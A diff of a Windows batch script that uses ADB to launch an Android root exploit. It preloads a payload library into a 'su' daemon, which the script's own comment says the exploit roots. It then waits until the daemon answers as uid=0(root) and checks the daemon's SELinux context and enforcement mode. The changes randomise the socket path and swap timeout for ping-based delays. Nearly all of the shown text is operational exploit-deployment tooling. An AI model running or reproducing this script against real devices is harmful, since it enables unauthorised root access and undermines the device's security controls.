@@ -134,26 +134,27 @@ if errorlevel 1 (
 )
 %ADB% shell "chmod 755 %DEV_TMP%/su" >nul 2>&1
 echo ==^> start userspace su daemon ^(the exploit roots the daemon process^)
-%ADB% shell "cd %DEV_TMP% && rm -f temp_su.sock su_daemon.log && LSPRIV_PERMISSIVE=1 LD_PRELOAD=./%PAYLOAD_NAME% setsid ./su --daemon >./su_daemon.log 2>&1 < /dev/null &"
+set "SOCK=%DEV_TMP%/temp_su_%RANDOM%%RANDOM%.sock"
+%ADB% shell "cd %DEV_TMP%; rm -f temp_su.sock su_daemon.log 2>/dev/null; LSPRIV_SU_SOCK=%SOCK% LSPRIV_PERMISSIVE=1 LD_PRELOAD=./%PAYLOAD_NAME% setsid ./su --daemon >./su_daemon.log 2>&1 < /dev/null &"
 set /a WAIT=0
 :wait_daemon
-%ADB% shell "test -S %DEV_TMP%/temp_su.sock" >nul 2>&1
+%ADB% shell "cd %DEV_TMP% && LSPRIV_SU_SOCK=%SOCK% ./su -c id" 2>nul | findstr /c:"uid=0(root)" >nul
 if not errorlevel 1 goto daemon_ready
 set /a WAIT+=1
-if %WAIT% GEQ 60 (
-    echo FAILED: su daemon socket did not appear
+if %WAIT% GEQ 45 (
+    echo FAILED: su daemon did not answer
     %ADB% shell "tail -5 %DEV_TMP%/su_daemon.log"
     exit /b 1
 )
-timeout /t 2 /nobreak >nul
+ping -n 5 127.0.0.1 >nul
 goto wait_daemon
 :daemon_ready
-echo   socket ready
+echo   daemon answers as root
 echo ==^> verify
-%ADB% shell "cd %DEV_TMP% && ./su -c id"
+%ADB% shell "cd %DEV_TMP% && LSPRIV_SU_SOCK=%SOCK% ./su -c id"
 %ADB% shell "p=$(pidof su | cut -d' ' -f1); echo daemon pid=$p sid=$(cat /proc/$p/attr/current 2>/dev/null)"
 %ADB% shell getenforce
-echo OK: userspace su ready: %DEV_TMP%/su -c "id"
+echo OK: userspace su ready: %DEV_TMP%/su -c "id" ^(socket %SOCK%^)
 exit /b 0
 
 :run_app
@@ -166,7 +167,7 @@ if "%COMP%"=="" (
     goto cleanup_fail
 )
 %ADB% shell am start -n %COMP% >nul 2>&1
-timeout /t 3 /nobreak >nul
+ping -n 4 127.0.0.1 >nul
 set "TPID="
 call :shell_line TPID "pidof %ROOT_APP%"
 if "%TPID%"=="" (
@@ -200,7 +201,7 @@ echo ==^> verify
 set "ENF="
 call :shell_line ENF "getenforce"
 if "%ENF%"=="" (
-    timeout /t 1 /nobreak >nul
+    ping -n 2 127.0.0.1 >nul
     call :shell_line ENF "getenforce"
 )
 if "%ENF%"=="" set "ENF=unknown"
